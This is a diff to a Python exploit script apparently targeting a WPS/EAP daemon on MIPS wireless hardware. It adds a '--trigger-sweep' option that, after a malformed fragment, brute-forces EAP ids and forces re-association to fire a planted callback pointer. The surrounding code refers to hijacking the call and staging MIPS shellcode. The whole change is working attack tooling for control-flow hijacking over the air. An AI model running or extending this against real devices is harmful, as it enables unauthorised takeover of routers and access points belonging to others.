@@ -31,6 +31,7 @@ from pathlib import Path
 
 sys.path.insert(0, str(Path(__file__).resolve().parent))
 from probe_captures import LOGS_DIR, sink  # noqa: E402
+from probe_dump import trigger_sweep  # noqa: E402
 from wifit3_wpsplinter import _u32, _wsc  # noqa: E402
 
 from wifit3.campaigns.auth_assoc import Association, WlanTransport, build_client_leaving  # noqa: E402
@@ -188,6 +189,15 @@ async def run(args) -> int:
         print(f"[=] after frag B: {describe(after)}")
         if after is None:
             print("[+] silence after frag B — consistent with a hijacked call; verify recovery separately")
+            if args.trigger_sweep:
+                # The pointer may be planted without the FACK path having run
+                # it. Sweep ids and re-associate: any frame the daemon accepts
+                # drives the callback, so brute force beats a computed id here.
+                await trigger_sweep(
+                    send, ev.eap.eap_id, wait=args.wait / 6, log=print,
+                    reassoc=lambda: assoc.associate(attempts=2))
+                after = await await_fack(transport, (ev.eap.eap_id + 1) & 0xFF, args.wait)
+                print(f"[=] after sweep: {describe(after)}")
         else:
             print("[-] matching daemon reply; send_data was not taken")
         out = sink(f"hijack_{int(time.time())}.txt", where=LOGS_DIR)
@@ -222,6 +232,10 @@ def main() -> int:
     staged.add_argument("--shellcode", action="store_true",
                         help="stage the reset+magic MIPS stub in frags_received and jump to it")
     parser.add_argument("--wait", type=float, default=6.0)
+    parser.add_argument("--trigger-sweep", action="store_true",
+                        help="after frag B, fire a spread of EAP ids plus a "
+                             "re-association to drive a planted callback whose "
+                             "id we cannot predict")
     args = parser.parse_args()
     logging.basicConfig(level=logging.INFO, format="%(levelname)s %(name)s: %(message)s")
     return asyncio.run(run(args))
